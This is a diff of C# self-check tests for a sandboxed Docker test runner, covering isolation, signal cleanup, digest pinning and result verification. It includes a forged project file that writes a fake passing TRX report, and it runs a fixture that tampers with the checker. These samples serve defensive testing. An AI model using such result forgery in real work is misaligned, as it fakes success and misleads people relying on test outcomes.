+            ("failed-summary", PassedRow, " outcome=\"Failed\"", "summary outcome 'Failed'"),
+            ("missing-summary-outcome", PassedRow, "", "summary outcome missing"),
+            ("missing-row-outcome", "<UnitTestResult testName=\"Fixture\" />", " outcome=\"Completed\"", "result without an outcome"),
+            ("no-rows", "", " outcome=\"Completed\"", "passed result rows (0) differ from the passed counter (1)"),
+        })
+        {
+            var rejected = VerifiedTrx(name, results, summary);
+            Require(rejected.Code != 0 && rejected.Output.Contains("runner: NO-TESTS-EXECUTED or invalid/failing TRX: " + message), $"verified TRX {name} accepted or misreported: {rejected.Code} {rejected.Output}");
+        }
+        (int Code, string Output) Assets(string name, string json)
+        {
+            var directory = Path.Combine(tmp, "assets-" + name);
+            Directory.CreateDirectory(Path.Combine(directory, "project", "obj"));
+            File.WriteAllText(Path.Combine(directory, "project", "obj", "project.assets.json"), json);
+            return InContainer(tool, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "packages", "/results"], [Core.Mount(directory, "/results", true)]);
+        }
+        var restored = Assets("control", "{\"version\":3,\"targets\":{\"net10.0\":{}},\"libraries\":{\"Example/1.0.0\":{\"type\":\"package\"}}}");
+        Require(restored.Code == 0 && restored.Output.Contains("resolved packages: 1"), "restore assets control rejected: " + restored.Output);
+        foreach (var (name, json) in new[] { ("bare-libraries", "{\"libraries\":{}}"), ("no-targets", "{\"version\":3,\"targets\":{},\"libraries\":{}}"), ("wrong-version", "{\"version\":2,\"targets\":{\"net10.0\":{}},\"libraries\":{}}") })
+        {
+            var rejected = Assets(name, json);
+            Require(rejected.Code != 0 && rejected.Output.Contains("Assets file is not a version 3 restore result with a target graph"), $"assets file {name} accepted: {rejected.Code} {rejected.Output}");
+        }
+        Pass("verified TRX rejects failed, not-executed and missing outcomes despite passing counters; assets files without a target graph are rejected (coherent controls pass)");
+
+        // the checker refuses to run with a writable results or tool mount
+        var writableResults = Path.Combine(tmp, "writable-results");
+        Directory.CreateDirectory(writableResults);
+        var writableCheck = Core.ContainerArgv(Pin.ImageRef, [Core.Mount(writableResults, "/results", false), Core.Mount(tool, "/tool", true)], ["dotnet", "run", "/tool/RunnerTools.cs", "--", "verdict", "packages"], true);
+        var (writableCode, _, writableError) = DockerClient.Capture(writableCheck.ToArray());
+        Require(writableCode != 0 && writableError.Contains("runner: writable results mount"), "writable results mount accepted by the checker");
+        var writableTool = Core.ContainerArgv(Pin.ImageRef, [Core.Mount(writableResults, "/results", true), Core.Mount(tool, "/tool", false)], ["dotnet", "run", "/tool/RunnerTools.cs", "--", "verdict", "packages"], true);
+        var (toolCode, _, toolError) = DockerClient.Capture(writableTool.ToArray());
+        Require(toolCode != 0 && toolError.Contains("runner: checker tool is writable"), "writable tool mount accepted by the checker");
+        Pass("verdict container fails closed on a writable results mount or a writable tool mount");
+    }
+
+    private static void EngineVerdict()
+    {
+        Require(DockerClient.Capture("info").Code == 0, "the engine is unreachable: start Docker");
+        Require(Cli.PrepareImage(), "pinned SDK image unavailable");
+        Verdict(ToolDirectory("tool"));
+    }
+
+    // Signal handling: a stage interrupted mid-run exits 130 and has removed its results directory by then, however slow the removal is.
+    // The delayed run injects 1.5 s into the removal (LINQ_RUNNER_TEST_CLEANUP_DELAY_MS) so that the signal thread and the main thread overlap deterministically.
+    // The seam is capped at 5 s and an invalid value means no delay: a huge value must not hold the runner (the wait below is 30 s), and a negative or non-numeric one must not break it.
+    private static void SignalChecks()
+    {
+        var tree = MakeTree("signal-tree");
+        foreach (var delay in new[] { "", "1500", "999999999", "-5", "abc" })
+        {
+            var tempBase = Path.Combine(tmp, "signal-tmp-" + delay.Replace("-", "n"));
+            Directory.CreateDirectory(tempBase);
+            var sleeper = MakeStub("stub-sleeper-" + delay.Replace("-", "n"), "sleep=60");
+            var start = new ProcessStartInfo(Path.Combine(tree, "artifacts", "runner", "linq-runner"), "unit") { UseShellExecute = false, WorkingDirectory = tree, RedirectStandardOutput = true, RedirectStandardError = true };
+            start.Environment["PATH"] = sleeper + ":" + Environment.GetEnvironmentVariable("PATH");
+            start.Environment["TMPDIR"] = tempBase;
+            // The plain run removes the variable so that a value inherited from the parent cannot turn it into a delayed run.
+            if (delay.Length == 0) start.Environment.Remove("LINQ_RUNNER_TEST_CLEANUP_DELAY_MS");
+            else start.Environment["LINQ_RUNNER_TEST_CLEANUP_DELAY_MS"] = delay;
+            using var process = Process.Start(start)!;
+            var output = new StringBuilder();
+            process.OutputDataReceived += (_, e) => { lock (output) output.AppendLine("stdout: " + e.Data); };
+            process.ErrorDataReceived += (_, e) => { lock (output) output.AppendLine("stderr: " + e.Data); };
+            process.BeginOutputReadLine();
+            process.BeginErrorReadLine();
+            string Diagnostics(string what)
+            {
+                var exited = process.HasExited;
+                string listing;
+                try { listing = string.Join(", ", Directory.EnumerateFileSystemEntries(tempBase, "*", SearchOption.AllDirectories).Select(p => Path.GetRelativePath(tempBase, p))); }
+                catch (Exception e) { listing = "unreadable: " + e.Message; }
+                string tail;
+                lock (output) tail = string.Join("\n", output.ToString().Split('\n').TakeLast(20));
+                return $"{what} (delay value [{delay}]; exited={exited}; exit code {(exited ? process.ExitCode.ToString(System.Globalization.CultureInfo.InvariantCulture) : "running")}; tempBase [{tempBase}] holds [{listing}]; runner output tail:\n{tail})";
+            }
+            try
+            {
+                var wait = Stopwatch.StartNew();
+                while (!File.Exists(Path.Combine(sleeper, "sleeping")) && wait.Elapsed < TimeSpan.FromSeconds(30)) Thread.Sleep(100);
+                Require(File.Exists(Path.Combine(sleeper, "sleeping")), Diagnostics("runner did not reach the container start"));
+                Require(Directory.GetDirectories(tempBase).Length == 1, Diagnostics("results directory missing while running"));
+                kill(process.Id, 15);
+                Require(process.WaitForExit(30_000), Diagnostics("runner did not exit on SIGTERM"));
+                process.WaitForExit();
+                Require(process.ExitCode == 130 && Directory.GetFileSystemEntries(tempBase).Length == 0, Diagnostics("SIGTERM left the results directory or a wrong exit code"));
+            }
+            finally { if (!process.HasExited) process.Kill(true); }
+        }
+        Pass("SIGTERM stops the running container client and removes the results directory before the runner exits 130 (also with a slow removal)");
+    }
+
+    private static void Engine()
+    {
+        Require(DockerClient.Capture("info").Code == 0, "the engine is unreachable: run the core slice (self-check-core) or start Docker");
+        Require(Cli.PrepareImage(), "pinned SDK image unavailable");
+        var sharedTag = "mcr.microsoft.com/dotnet/sdk:" + PinnedSdk;
+        var sharedBefore = DockerClient.Capture("image", "inspect", "--format", "{{.Id}}", sharedTag).Out;
+        var tree = MakeTree("engine-tree");
+        var tool = ToolDirectory("tool");
+
+        // cwd independence and image identity through the real engine
+        var cwd = RunRunner(tree, ["security"], cwd: Path.Combine(tree, "docker", "test"));
+        Require(cwd.Code == 0 && cwd.Output.Contains("IMAGE: ref="), "runner from docker/test cwd");
+        var independent = DockerClient.Capture("image", "inspect", "--format", "{{.Id}}", Pin.ImageRef).Out.Trim();
+        Require(cwd.Output.Split('\n').Contains($"IMAGE: ref={Pin.ImageRef} id={independent}"), "image identity line");
+        Pass("runner from docker/test cwd; digest image identity line equals an independent inspect");
+
+        // forged TRX with zero tests, red-first, then the tamper payload and the offline positive control
+        UseSolution(tree, "docker/test/fixtures/real/real.csproj");
+        var forgedDirectory = Path.Combine(tree, "docker", "test", "fixtures", "forged");
+        Directory.CreateDirectory(forgedDirectory);
+        File.WriteAllText(Path.Combine(forgedDirectory, "forged.csproj"), "<Project>\n  <Import Project=\"Sdk.props\" Sdk=\"Microsoft.NET.Sdk\" />\n  <PropertyGroup><TargetFramework>net10.0</TargetFramework></PropertyGroup>\n  <Import Project=\"Sdk.targets\" Sdk=\"Microsoft.NET.Sdk\" />\n  <Target Name=\"VSTest\">\n    <MakeDir Directories=\"$(VSTestResultsDirectory)\" />\n    <WriteLinesToFile File=\"$(VSTestResultsDirectory)/forged.trx\" Overwrite=\"true\" Lines=\"&lt;TestRun&gt;&lt;ResultSummary&gt;&lt;Counters executed='1' failed='0' /&gt;&lt;/ResultSummary&gt;&lt;/TestRun&gt;\" />\n  </Target>\n</Project>\n");
+        UseSolution(tree, "docker/test/fixtures/forged/forged.csproj");
+        var forged = Stage(tree, "unit");
+        Require(forged.Code != 0 && Regex.IsMatch(forged.Output, "NO-TESTS-EXECUTED|runner:.*mismatch"), "forged TRX with zero tests turned unit green or was rejected for an unrelated reason: " + Tail(forged.Output));
+        Pass("forged TRX with zero tests rejected");
+
+        UseSolution(tree, "docker/test/fixtures/tamper/tamper.csproj");
+        var tamper = Stage(tree, "unit");
+        Require(tamper.Output.Contains("LINQ12-TAMPER-OBSERVED tool source is read-only"), "the attack on the delivered tool was not attempted");
+        Require(tamper.Output.Contains("LINQ12-TAMPER-OBSERVED built checker replaced and accepts any input"), "the pre-built checker replacement was not applied in the first container");
+        Require(tamper.Code != 0 && tamper.Output.Contains("runner: NO-TESTS-EXECUTED or invalid/failing TRX: missing passed"), "tampered first container changed the verdict: exit " + tamper.Code + "; " + Tail(tamper.Output));
+        Pass("first-container tampering (tool overwrite refused, built checker replaced) rejected by the second-container checker");
+
+        UseSolution(tree, "docker/test/fixtures/real/real.csproj");
+        var real = Stage(tree, "unit");
+        Require(real.Code == 0 && real.Output.Contains("Executed 1 tests; failed 0."), "offline executable positive control: " + real.Output);
+        Pass("offline executable positive control (a console program that writes its own TRX) is accepted");
+
+        var program = Path.Combine(tree, "docker", "test", "fixtures", "real", "Program.cs");
+        var original = File.ReadAllText(Path.Combine(root, "docker", "test", "fixtures", "real", "Program.cs"));
+        (int Code, string Output) WithProgram(string text) { File.WriteAllText(program, text); return Stage(tree, "unit"); }
+        var mismatch = WithProgram(original.Replace("Passed: 1", "Passed: 2"));
+        Require(mismatch.Code != 0 && Regex.IsMatch(mismatch.Output, "runner:.*mismatch"), "console mismatch accepted: " + Tail(mismatch.Output));
+        var assembly = WithProgram(original.Replace("real.dll", "missing.dll"));
+        Require(assembly.Code != 0 && Regex.IsMatch(assembly.Output, "runner:.*test assembly"), "missing test assembly accepted: " + Tail(assembly.Output));
+        Pass("console mismatch and missing assembly rejected");
+        // Five coherent result rows and counters, so only the comparison with the console summary (one test) can reject it.
+        const string OneRow = "<UnitTestResult testName=\\\"arithmetic\\\" outcome=\\\"Passed\\\" />";
+        Require(original.Contains(OneRow), "the real fixture no longer has the expected result row");
+        var five = WithProgram(original.Replace("executed=\\\"1\\\" passed=\\\"1\\\"", "executed=\\\"5\\\" passed=\\\"5\\\"").Replace(OneRow, string.Concat(Enumerable.Repeat(OneRow, 5))));
+        Require(five.Code != 0 && five.Output.Contains("Passed!  - Failed: 0, Passed: 1, Skipped: 0, Total: 1") && five.Output.Contains("invalid/failing TRX: console/TRX mismatch"), "TRX 5 versus console 1 not rejected by the comparison arm: " + Tail(five.Output));
+        Pass("TRX count differing from a consistent console summary rejected by the comparison arm");
+        var passedCounter = WithProgram(original.Replace(" passed=\\\"1\\\"", string.Empty));
+        Require(passedCounter.Code != 0 && passedCounter.Output.Contains("invalid/failing TRX: missing passed"), "passed-counter arm: " + Tail(passedCounter.Output));
+        Pass("TRX without a passed counter rejected by the passed-counter arm");
+        var summary = WithProgram(string.Join('\n', original.Split('\n').Where(l => !l.Contains("Console.WriteLine"))));
+        Require(summary.Code != 0 && summary.Output.Contains("invalid/failing TRX: missing console test summary"), "missing-summary arm: " + Tail(summary.Output));
+        Pass("run without a console test summary rejected by the missing-summary arm");
+        File.WriteAllText(program, original);
+
+        // forwarded invocation through the real engine and the stand-in log (security and unit use two containers)
+        var forward = MakeStub("stub-forward", "forward=1");
+        var forwardSecurity = Stage(tree, "security", forward);
+        Require(forwardSecurity.Code == 0 && forwardSecurity.Output.Contains("resolved packages: 0") && !forwardSecurity.Output.Contains("\nrunner:"), "forwarded security stage");
+        Require(Calls(forward).Count(c => c[0] == "run") == 2 && !Calls(forward).Any(c => c[0] == "pull"), "forwarded run count or pull");
+        Pass("forwarded Docker invocation: two containers, no pull of a present image, security scope output");
+        UseSolution(tree, "docker/test/fixtures/real/real.csproj");
+        var forwardUnit = MakeStub("stub-forward-unit", "forward=1");
+        Require(Stage(tree, "unit", forwardUnit).Code == 0 && Calls(forwardUnit).Count(c => c[0] == "run") == 2, "forwarded unit stage");
+        Pass("unit uses two containers with an isolated checker");
+
+        // stage scope output on the other stages
+        foreach (var stage in new[] { "lint", "production", "integration" })
+        {
+            UseSolution(tree, "Linq.Lite.slnx".Replace("Linq.Lite.slnx", "docker/test/fixtures/real/real.csproj"));
+            File.Copy(Path.Combine(root, "Linq.Lite.slnx"), Path.Combine(tree, "Linq.Lite.slnx"), true);
+            var result = Stage(tree, stage);
+            Require(result.Code == 0 && result.Output.Contains("CHECKED:") && result.Output.Contains("NOT CHECKED:"), $"{stage} baseline or scope output");
+        }
+        var scope = forwardSecurity.Output;
+        Require(scope.Contains("not a security audit pass") && !scope.Contains("security passed", StringComparison.OrdinalIgnoreCase), "security audit overclaim");
+        var noScope = string.Join('\n', scope.Split('\n').Where(l => !l.Contains("NOT CHECKED:")));
+        Require(!(noScope.Contains("CHECKED:") && noScope.Contains("NOT CHECKED:")), "scope detector mutant");
+        Pass("stage scope output on every stage; security never claims an audit");
+
+        // container probes
+        var probe = InContainer(tool, ["dotnet", "run", "/tool/Probe.cs", "--", "interpreters"]);
+        Require(probe.Code == 0, "base image has a shell and no interpreter: " + probe.Output);
+        Pass("base image has a shell and no Python");
+        Require(InContainer(tool, ["dotnet", "run", "/tool/Probe.cs", "--", "privileges"]).Code == 0, "capabilities or no-new-privileges");
+        Pass("container privilege restrictions (no capabilities, no-new-privileges)");
+        var isolation = InContainer(tool, ["dotnet", "run", "/tool/Probe.cs", "--", "isolation"]);
+        Require(isolation.Code == 0, "network/env/read-only/socket probe: " + isolation.Output);
+        Require(InContainer(tool, ["linq12-nonexistent-probe"]).Code == 127, "probe invalid-command control");
+        Pass("network, environment, source and socket isolation (with invalid-command control)");
+
+        Verdict(tool);
+
+        // writable submount under /source stops the stage before it builds
+        var submount = Path.Combine(tmp, "writable-submount");
+        Directory.CreateDirectory(submount);
+        var (subCode, subOutput) = InContainer(tool, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "stage", "production"], [Core.Mount(submount, "/source/docker/test/fixtures/passed", false)]);
+        Require(subCode != 0 && subOutput.Contains("runner: writable mount under /source: /source/docker/test/fixtures/passed") && !subOutput.Contains("dotnet build"), "writable submount accepted");
+        Pass("writable submount stops stage");
+
+        // source copy failure: a real unreadable file
+        var unreadableTree = MakeTree("unreadable-tree");
+        var unreadable = Path.Combine(unreadableTree, "docker", "test", "fixtures", "passed", "unreadable.txt");
+        File.WriteAllText(unreadable, "x");
+        File.SetUnixFileMode(unreadable, UnixFileMode.None);
+        var copyFailure = Stage(unreadableTree, "production");
+        File.SetUnixFileMode(unreadable, UnixFileMode.UserRead | UnixFileMode.UserWrite);
+        if (copyFailure.Code != 0 && copyFailure.Output.Contains("runner: source copy failed")) { Require(!copyFailure.Output.Contains("CHECKED:"), "stage ran after source copy failure"); Pass("source copy failure (a real unreadable file) stops stage"); }
+        else Skip("source copy failure: this engine let the container read a mode 000 file (bind-mount ownership); code=" + copyFailure.Code);
+
+        // tool compiler failure is visible; AOT default mutant
+        var broken = Path.Combine(tmp, "broken-tool");
+        Directory.CreateDirectory(broken);
+        File.WriteAllText(Path.Combine(broken, "RunnerTools.cs"), Encoding.UTF8.GetString(StaleBinary.Read("runner/tools/RunnerTools.cs")!) + "\nthis is invalid C sharp\n");
+        var compile = InContainer(broken, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "sdk-version", "/source/global.json"]);
+        Require(compile.Code != 0 && compile.Output.Contains("error CS"), "tool compiler error hidden");
+        var aotDefault = Path.Combine(tmp, "aot-default-tool");
+        Directory.CreateDirectory(aotDefault);
+        File.WriteAllText(Path.Combine(aotDefault, "RunnerTools.cs"), string.Join('\n', Encoding.UTF8.GetString(StaleBinary.Read("runner/tools/RunnerTools.cs")!).Split('\n').Where(l => !l.Contains("PublishAot=false"))));
+        var aot = InContainer(aotDefault, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "sdk-version", "/source/global.json"]);
+        Require(aot.Code != 0 && aot.Output.Contains("NU1301"), "AOT-default mutant failed for another reason: " + aot.Output);
+        Pass("tool compiler failure visible; the offline file-based tool requires its AOT override");
+
+        // SDK mismatch, missing version, missing global.json
+        File.Copy(Path.Combine(root, "Linq.Lite.slnx"), Path.Combine(tree, "Linq.Lite.slnx"), true);
+        var globalPath = Path.Combine(tree, "global.json");
+        var originalGlobal = File.ReadAllText(Path.Combine(root, "global.json"));
+        File.WriteAllText(globalPath, originalGlobal.Replace(PinnedSdk, "10.0.999"));
+        var mismatchSdk = Stage(tree, "production");
+        Require(mismatchSdk.Code != 0 && mismatchSdk.Output.Contains("runner:"), "SDK mismatch accepted or without runner marker");
+        File.WriteAllText(globalPath, "{\"sdk\":{\"rollForward\":\"disable\"}}\n");
+        Require(Stage(tree, "production").Output.Contains("runner: global.json missing, malformed or lacks sdk.version"), "missing SDK version accepted");
+        File.Delete(globalPath);
+        Require(Stage(tree, "production").Output.Contains("runner: global.json missing, malformed or lacks sdk.version"), "missing global.json accepted");
+        File.WriteAllText(globalPath, originalGlobal);
+        Pass("SDK mismatch, missing SDK version, missing global.json");
+
+        // compile mutant and restored baselines
+        var sourceFile = Directory.EnumerateFiles(Path.Combine(tree, "src"), "*.cs", SearchOption.AllDirectories).Where(p => !p.Contains("/obj/") && !p.Contains("/bin/")).OrderBy(p => p, StringComparer.Ordinal).First();
+        var originalSource = File.ReadAllText(sourceFile);
+        File.AppendAllText(sourceFile, "\nthis is not valid C sharp syntax\n");
+        foreach (var stage in new[] { "production", "lint" }) Require(Stage(tree, stage).Code != 0, $"{stage} compile mutant");
+        File.WriteAllText(sourceFile, originalSource);
+        foreach (var stage in new[] { "production", "lint" }) Require(Stage(tree, stage).Code == 0, $"{stage} restore differs from baseline");
+        Pass("compile mutant red on production and lint, restored baselines green");
+
+        // integration mutant and the large-stderr drain
+        var verify = Path.Combine(tree, "eng", "scripts", "Verify.cs");
+        var originalVerify = File.ReadAllText(verify);
+        File.WriteAllText(verify, originalVerify.Replace("null:source", "LINQ12-impossible"));
+        var integrationMutant = Stage(tree, "integration");
+        Require(integrationMutant.Code == 1 && integrationMutant.Output.Contains("AssertionError"), "integration mutant");
+        File.WriteAllText(verify, originalVerify);
+        var hostProgram = Path.Combine(tree, "src", "Linq.Lite.Build", "Program.cs");
+        var originalHost = File.ReadAllText(hostProgram);
+        File.WriteAllText(hostProgram, originalHost.Replace("if (args.Length == 2", "Console.Error.Write(new string('x', 131072));\nif (args.Length == 2"));
+        Require(Stage(tree, "integration").Code == 0, "large stderr probe");
+        File.WriteAllText(hostProgram, originalHost);
+        Require(Stage(tree, "integration").Code == 0, "integration restore differs from baseline");
+        Pass("integration mutant red, restored baseline green, subprocess drains large stderr");
+
+        // colon path
+        var colonTree = Path.Combine(tmp, "a:b");
+        try
+        {
+            Directory.CreateDirectory(colonTree);
+            var copy = MakeTree("colon-source");
+            CopyDirectory(copy, colonTree);
+            var colon = Stage(colonTree, "security");
+            Require(colon.Code == 0, "colon path security stage: " + colon.Output);
+            Pass("colon path security stage");
+        }
+        catch (IOException) { Skip("colon path: filesystem cannot create directory with colon"); }
+
+        // digest identity survives a decoy tag
+        var decoyId = DockerClient.Capture("image", "inspect", "--format", "{{.Id}}", "mcr.microsoft.com/dotnet/sdk:10.0.302").Out.Trim();
+        if (decoyId.Length != 0 && decoyId != independent)
+        {
+            var candidate = "linq-lite-selfcheck-decoy/sdk:" + Guid.NewGuid().ToString("N")[..8];
+            Require(DockerClient.Capture("tag", decoyId, candidate).Code == 0, "could not set private decoy tag");
+            try
+            {
+                var retag = Stage(tree, "production");
+                Require(retag.Code == 0 && retag.Output.Contains($"IMAGE: ref={Pin.ImageRef} id={independent}"), "decoy changed digest run");
+                Require(DockerClient.Capture("tag", decoyId, Pin.ImageRef).Code != 0, "digest tag accepted");
+                Pass("digest identity survives decoy tag");
+            }
+            finally { DockerClient.Capture("rmi", candidate); }
+        }
+        else Skip("digest identity: no distinct local decoy image");
+
+        var sharedAfter = DockerClient.Capture("image", "inspect", "--format", "{{.Id}}", sharedTag).Out;
+        Require(sharedBefore == sharedAfter, "operator SDK tag changed");
+        Pass("operator SDK tag unchanged");
+    }
+
+    private static void CopyDirectory(string source, string destination)
+    {
+        foreach (var directory in Directory.EnumerateDirectories(source, "*", SearchOption.AllDirectories)) Directory.CreateDirectory(Path.Combine(destination, Path.GetRelativePath(source, directory)));
+        foreach (var file in Directory.EnumerateFiles(source, "*", SearchOption.AllDirectories))
+        {
+            var target = Path.Combine(destination, Path.GetRelativePath(source, file));
+            File.Copy(file, target, true);
+            File.SetUnixFileMode(target, File.GetUnixFileMode(file));
+        }
+    }
+}
